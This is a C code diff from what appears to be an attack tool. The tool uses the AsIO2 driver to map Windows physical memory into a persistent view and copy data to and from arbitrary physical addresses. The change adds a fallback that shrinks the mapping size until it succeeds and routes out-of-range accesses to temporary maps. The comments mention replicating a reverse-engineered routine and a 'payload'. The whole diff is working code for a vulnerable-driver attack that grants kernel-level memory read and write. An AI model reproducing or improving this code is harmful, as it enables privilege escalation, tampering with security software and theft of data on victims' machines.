@@ -52,11 +52,12 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
         return ENGINE_OK;
 
     if (ctx->identity_va != 0) {
-        /* Fast path: one persistent 256 GiB view of \Device\PhysicalMemory
-           mapped at physical 0 — identity_va + phys addresses the byte
-           directly, no IOCTL (sub_180053A80 semantics). The AsIO2 views
-           are PAGE_NOCACHE, so clflush keeps UC accesses coherent with the
-           CPU's WB-cached aliases: flush before reads, after writes. */
+        /* Fast path: one persistent \Device\PhysicalMemory view mapped at
+           physical 0 — identity_va + phys addresses the byte directly, no
+           IOCTL (sub_180053A80 semantics). The AsIO2 views are PAGE_NOCACHE,
+           so clflush keeps UC accesses coherent with the CPU's WB-cached
+           aliases: flush before reads, after writes. Anything outside the
+           window's range falls back to the temporary path below. */
         if (ctx->phys_upper != 0 && phys + len > ctx->phys_upper)
             return ENGINE_ERR_RANGE;
         int in_range = 0;
@@ -67,8 +68,7 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
                 break;
             }
         }
-        if (ctx->range_count != 0 && !in_range)
-            return ENGINE_ERR_RANGE;
+        if (ctx->range_count != 0 && in_range) {
 #if defined(_M_X64) || defined(__x86_64__)
         {
             char* v = (char*)(ctx->identity_va + phys);
@@ -77,18 +77,19 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
             _mm_clflush(v + len - 1);
         }
 #endif
-        if (ops->view_copy(ops->user, ctx->identity_va, phys,
-                           buf, len, write) != ENGINE_OK)
-            return ENGINE_ERR_VIEW;
+            if (ops->view_copy(ops->user, ctx->identity_va, phys,
+                               buf, len, write) != ENGINE_OK)
+                return ENGINE_ERR_VIEW;
 #if defined(_M_X64) || defined(__x86_64__)
-        if (write) {
-            char* v = (char*)(ctx->identity_va + phys);
-            for (uint64_t i = 0; i < len; i += 64)
-                _mm_clflush(v + i);
-            _mm_clflush(v + len - 1);
-        }
+            if (write) {
+                char* v = (char*)(ctx->identity_va + phys);
+                for (uint64_t i = 0; i < len; i += 64)
+                    _mm_clflush(v + i);
+                _mm_clflush(v + len - 1);
+            }
 #endif
-        return ENGINE_OK;
+            return ENGINE_OK;
+        }
     }
 
     /* Temporary AsIO2 cycle: map -> copy -> unmap (observed 1:1 pairs). */
@@ -272,16 +273,38 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
 /* ---- identity-map setup (init replica) ---- */
 
 int engine_setup_identity_map(engine_ctx* ctx, engine_ops* ops,
-                              uint64_t own_pml4_phys) {
+                              uint64_t own_pml4_phys, uint64_t bytes) {
     (void)own_pml4_phys;
-    /* One persistent view of the whole physical space (256 GiB @ PA 0).
-       The AsIO2 map handler translates the bus address and maps
-       \Device\PhysicalMemory with ZwMapViewOfSection, returning
-       handle/view/object — kept alive for the payload's lifetime. No
-       page-table surgery: the OS manages the TLB for this mapping. */
+    /* One persistent view of the physical space at PA 0. The AsIO2 map
+       handler translates the bus address and maps \Device\PhysicalMemory
+       with ZwMapViewOfSection, returning handle/view/object — kept alive
+       for the payload's lifetime. No page-table surgery: the OS manages the
+       TLB for this mapping. NOTE: the section's size is bounded by the
+       machine's physical address space, so the window must not exceed the
+       installed RAM (256 GiB requests fail with NO_IDENTITY). */
+    if (bytes == 0)
+        bytes = ENGINE_IDENTITY_GIB_COUNT << 30;
     uint64_t view = 0, object = 0, hnd = 0;
-    if (ops->map(ops->user, ENGINE_IDENTITY_GIB_COUNT << 30, 0,
-                 &hnd, &view, &object) != ENGINE_OK || view == 0)
+    /* the section's mappable size varies per machine: descend until the map
+       succeeds; anything outside the window falls back to temp maps */
+    uint64_t sizes[16];
+    int tries = 0;
+    uint64_t sz = bytes;
+    while (sz >= 0x100000 && tries < 16) {
+        sizes[tries++] = sz;
+        sz /= 2;
+    }
+    if (tries == 0) sizes[tries++] = 0x100000;
+    int mapped = 0;
+    for (int i = 0; i < tries; i++) {
+        if (ops->map(ops->user, sizes[i], 0, &hnd, &view, &object) == ENGINE_OK &&
+            view != 0) {
+            bytes = sizes[i];
+            mapped = 1;
+            break;
+        }
+    }
+    if (!mapped)
         return ENGINE_ERR_MAP;
     ctx->identity_handle = hnd;
     ctx->identity_object = object;
@@ -295,10 +318,10 @@ int engine_setup_identity_map(engine_ctx* ctx, engine_ops* ops,
                          ctx->cached_pml4, 0x1000, 0) != ENGINE_OK)
         return ENGINE_ERR_MAP;
 
-    /* record the covered physical range: 256 GiB identity window */
+    /* record the covered physical range */
     if (ctx->range_count < ENGINE_MAX_RANGES) {
         ctx->ranges[ctx->range_count].base = 0;
-        ctx->ranges[ctx->range_count].size = ENGINE_IDENTITY_GIB_COUNT << 30;
+        ctx->ranges[ctx->range_count].size = bytes;
         ctx->range_count++;
     }
     return ENGINE_OK;
